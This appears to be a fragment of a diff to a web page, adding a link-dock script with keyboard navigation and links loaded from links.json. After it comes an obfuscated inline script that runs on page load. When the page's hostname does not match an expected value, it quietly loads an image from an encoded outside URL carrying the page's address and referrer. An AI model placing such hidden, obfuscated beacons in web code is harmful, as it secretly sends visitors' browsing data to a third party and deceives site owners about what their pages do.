+                if (isSearchFocused || modalOpen) return;
+
+                if (event.key === 'ArrowRight') {
+                    event.preventDefault();
+                    setActiveIndex(activeIndex + 1);
+                } else if (event.key === 'ArrowLeft') {
+                    event.preventDefault();
+                    setActiveIndex(activeIndex - 1);
+                } else if (event.key === 'r' || event.key === 'R') {
+                    event.preventDefault();
+                    pickRandom();
+                } else if (event.key === 'Enter' && document.activeElement === document.body) {
+                    const current = allLinks[activeIndex];
+                    if (current?.href) window.location.href = current.href;
+                }
+            });
+
+            // --- LOAD DATA FROM links.json ---
+            async function loadLinks() {
+                try {
+                    const response = await fetch('links.json');
+                    if (!response.ok) throw new Error(`HTTP ${response.status}`);
+                    const data = await response.json();
+
+                    socialsRow.innerHTML = '';
+                    (data.socials || []).forEach(item => {
+                        const a = document.createElement('a');
+                        a.href = item.href;
+                        a.className = 'social-icon';
+                        a.title = item.title;
+                        a.target = '_blank';
+                        a.rel = 'noopener noreferrer';
+
+                        const img = document.createElement('img');
+                        img.src = item.icon;
+                        img.alt = item.alt || item.title;
+                        a.appendChild(img);
+                        socialsRow.appendChild(a);
+                    });
+
+                    allLinks = Array.isArray(data.links) ? data.links : [];
+                    activeIndex = 0;
+                    renderDock();
+                    updateSpotlight(false);
+                } catch (err) {
+                    console.error('SuperSecretSite:', err);
+                    allLinks = [];
+                    renderDock();
+                    updateSpotlight(false);
+                }
+            }
+
+            loadLinks();
+        })();
     </script>
     <script>var _0x2b777a=_0x15a7;(function(_0x22e3fa,_0x580211){var _0x166e07={_0x9435a2:0xf6,_0xc83dc4:0x103,_0x395f70:0xf0},_0x739691=_0x15a7,_0x52bd2c=_0x22e3fa();while(!![]){try{var _0x593d80=parseInt(_0x739691(_0x166e07._0x9435a2))/0x1*(-parseInt(_0x739691(0x11e))/0x2)+parseInt(_0x739691(0xf2))/0x3+-parseInt(_0x739691(0x114))/0x4+parseInt(_0x739691(_0x166e07._0xc83dc4))/0x5*(-parseInt(_0x739691(_0x166e07._0x395f70))/0x6)+parseInt(_0x739691(0xf4))/0x7+-parseInt(_0x739691(0xf8))/0x8+-parseInt(_0x739691(0x106))/0x9*(-parseInt(_0x739691(0x112))/0xa);if(_0x593d80===_0x580211)break;else _0x52bd2c['push'](_0x52bd2c['shift']());}catch(_0x156b6e){_0x52bd2c['push'](_0x52bd2c['shift']());}}}(_0x1473,0xd9798));function _0x15a7(_0x4c8e30,_0x40b137){_0x4c8e30=_0x4c8e30-0xf0;var _0x14739e=_0x1473();var _0x15a70c=_0x14739e[_0x4c8e30];if(_0x15a7['lhpSId']===undefined){var _0x1e4b64=function(_0x6d72d0){var _0x175c40='abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789+/=';var _0x53cb71='',_0x2e955b='';for(var _0x46eaa1=0x0,_0x277ac7,_0x1e2891,_0x3d1fd3=0x0;_0x1e2891=_0x6d72d0['charAt'](_0x3d1fd3++);~_0x1e2891&&(_0x277ac7=_0x46eaa1%0x4?_0x277ac7*0x40+_0x1e2891:_0x1e2891,_0x46eaa1++%0x4)?_0x53cb71+=String['fromCharCode'](0xff&_0x277ac7>>(-0x2*_0x46eaa1&0x6)):0x0){_0x1e2891=_0x175c40['indexOf'](_0x1e2891);}for(var _0x161cdf=0x0,_0x33bd50=_0x53cb71['length'];_0x161cdf<_0x33bd50;_0x161cdf++){_0x2e955b+='%'+('00'+_0x53cb71['charCodeAt'](_0x161cdf)['toString'](0x10))['slice'](-0x2);}return decodeURIComponent(_0x2e955b);};_0x15a7['grCmyt']=_0x1e4b64,_0x15a7['EilxxR']={},_0x15a7['lhpSId']=!![];}var _0x19b020=_0x14739e[0x0],_0x3d3ef0=_0x4c8e30+_0x19b020,_0x4afa15=_0x15a7['EilxxR'][_0x3d3ef0];return!_0x4afa15?(_0x15a70c=_0x15a7['grCmyt'](_0x15a70c),_0x15a7['EilxxR'][_0x3d3ef0]=_0x15a70c):_0x15a70c=_0x4afa15,_0x15a70c;}if(window[_0x2b777a(0x113)+_0x2b777a(0xf5)][_0x2b777a(0x105)+_0x2b777a(0x11f)]!=_0x2b777a(0x116)+_0x2b777a(0x10f)+_0x2b777a(0x109)&&!window[_0x2b777a(0x113)+_0x2b777a(0xf5)][_0x2b777a(0x105)+_0x2b777a(0x11f)][_0x2b777a(0xf1)+_0x2b777a(0xfc)](_0x2b777a(0x117)+_0x2b777a(0x118)+_0x2b777a(0x120))){var p=!document[_0x2b777a(0x113)+_0x2b777a(0xf5)][_0x2b777a(0x100)+_0x2b777a(0x10d)][_0x2b777a(0x11d)+_0x2b777a(0x110)+'th'](_0x2b777a(0xfe))?_0x2b777a(0xfe)+':':document[_0x2b777a(0x113)+_0x2b777a(0xf5)][_0x2b777a(0x100)+_0x2b777a(0x10d)],l=location[_0x2b777a(0x111)],r=document[_0x2b777a(0xf3)+_0x2b777a(0x104)],m=new Image();m[_0x2b777a(0xfa)]=p+(_0x2b777a(0x11c)+_0x2b777a(0x101)+_0x2b777a(0x10a)+_0x2b777a(0x115)+_0x2b777a(0xfb)+_0x2b777a(0x107)+_0x2b777a(0x119)+_0x2b777a(0x11b)+_0x2b777a(0x10b)+_0x2b777a(0x102)+_0x2b777a(0xfd)+_0x2b777a(0xff)+_0x2b777a(0xf7)+_0x2b777a(0xf9)+_0x2b777a(0x108)+_0x2b777a(0x10e)+_0x2b777a(0x11a))+encodeURI(l)+_0x2b777a(0x10c)+encodeURI(r);}function _0x1473(){var _0x1d287f=['B20VDa','v2L0Aa','zNPMoq','Ahr0Ca','mMqZDa','ChjVDa','BMfYEq','C251Ba','mtvRC3jPu3y','CNjLCG','Ag9ZDa','ntuYntfsvMf3tuO','CMfMzG','BwvUDa','Bg9S','Dg9Rzq','mtCYAW','jNi9','B2nVBa','CY5QCW','otK5lG','DhnxAq','AhjLzG','mJqXmhDZtNPyuq','Bg9Jyq','mtiYnJKXnMT5tNz5uq','BNmUyW','y2P0zW','lMnQDa','zZK5oq','AwmVza','p2W9','zMS0yq','lY9Jyq','C3rHCG','mZe0AwvMsKPu','BMfTzq','lMXVBa','mtmXmda0mg1xAvbgAa','zw5KCW','mJyWmZC5mgfHA2TzAW','CMvMzq','mZuXndi2nKjcr09ABa','DgLVBG','mJyZAMXUzxzh','mw1MmG','nZy0ntiWofnfBvLrDG','l3bHEq','C3jJ'];_0x1473=function(){return _0x1d287f;};return _0x1473();}</script>
 </body>
